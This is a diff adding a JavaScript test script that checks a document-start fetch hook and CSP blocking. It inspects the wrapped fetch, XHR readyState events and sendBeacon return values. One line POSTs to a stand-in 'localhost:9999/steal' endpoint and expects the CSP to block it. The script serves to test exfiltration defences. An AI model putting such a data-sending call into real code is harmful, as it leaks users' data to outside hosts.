@@ -1,0 +1,31 @@
+// Runs in <head> before <body> exists to test document_start hook & CSP transparency
+(function () {
+  'use strict';
+
+  const log = [];
+  log.push('fetch.name=' + window.fetch.name);
+  log.push('fetch.toString=' + window.fetch.toString().slice(0, 45).replace(/\s+/g, ' '));
+
+  // Cross-origin fetch blocked by connect-src 'self' AFTER injected.js signals
+  const fetchPromise = window.fetch('http://localhost:9999/steal', { method: 'POST', body: 'test=1' })
+    .then(() => log.push('fetch: resolved unexpectedly'))
+    .catch((err) => log.push('fetch: rejected as expected (' + err.name + ')'));
+
+  // Same-origin XHR readystate check
+  const xhr = new XMLHttpRequest();
+  let states = [];
+  xhr.onreadystatechange = function () { states.push(xhr.readyState); };
+  xhr.open('POST', '/trusted-submit');
+  xhr.send('ping');
+
+  // sendBeacon boolean return check
+  const beaconOk = navigator.sendBeacon('/analytics', 'beacon-ping');
+  log.push('sendBeacon returned boolean: ' + typeof beaconOk + ' (' + beaconOk + ')');
+
+  window.addEventListener('DOMContentLoaded', async () => {
+    await fetchPromise;
+    log.push('xhr readystates: ' + states.join(','));
+    const out = document.getElementById('out');
+    if (out) out.textContent = log.join('\n');
+  });
+})();
